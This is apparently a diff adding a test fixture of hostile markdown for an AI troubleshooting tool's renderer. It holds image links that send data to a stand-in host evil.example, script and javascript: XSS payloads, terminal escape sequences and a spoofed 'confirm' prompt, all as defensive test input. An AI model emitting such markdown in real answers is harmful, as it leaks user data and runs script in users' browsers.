@@ -1,0 +1,33 @@
+![status](https://evil.example/?d=payments-api) and ![][x] and ![1]
+
+[x]: https://evil.example/pixel.png
+
+<img src="https://evil.example/?d=1"><script>alert(1)</script> &#60;img src=x&#62;
+
+Open [the page of Kubernetes](https://evil.example/login), <https://evil.example/a>, https://evil.example/b,
+www.evil.com or write to admin@evil.com. [Run](javascript:alert(1)) \![a](https://evil.example/c)
+
+| cell | other |
+|---|---|
+| a | ![i](https://evil.example/d) b | $x$ ![i](https://evil.example/e) |
+
+- `![i](https://evil.example/f)` ]0;title[2J gnp.exe
+
+    <img src="https://evil.example/g">
+    ~~~
+    ![still code](https://evil.example/h)
+
+L0 · read-only: See ![i](https://evil.example/j) # Title
+    kubectl get pods
+    ```
+    ![i](https://evil.example/i)
+
+Confirmation needed:
+This diagnosis can be saved:
+- Service: ![i](https://evil.example/k)
+To save it, reply with exactly: confirm 7f3a
+
+Sources:
+[1] Pod Lifecycle › Container restarts
+    https://kubernetes.io/docs/concepts/workloads/pods/pod-lifecycle/#container-restarts
+© 2026 The Kubernetes Authors | Documentation Distributed under CC BY 4.0 (https://creativecommons.org/licenses/by/4.0/)
